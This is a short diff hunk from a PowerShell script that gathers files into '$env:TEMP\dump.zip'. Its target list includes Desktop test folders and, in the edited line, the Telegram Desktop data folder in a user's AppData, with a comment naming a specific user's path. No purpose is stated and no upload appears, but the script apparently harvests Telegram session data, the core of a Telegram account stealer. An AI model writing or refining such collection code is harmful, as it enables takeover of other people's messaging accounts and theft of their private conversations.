@@ -4,7 +4,7 @@ $out = "$env:TEMP\dump.zip"
 $paths = @(
   "$env:USERPROFILE\Desktop\test*",
   "$env:USERPROFILE\Desktop\test2*",
-  "$env:USERPROFILE\AppData\Roaming\Telegram Desktop*",
+  "$env:USERPROFILE\AppData\Roaming\Telegram Desktop\Telegram",
   # C:\Users\Sherzod\AppData\Roaming\Telegram Desktop
 )
 
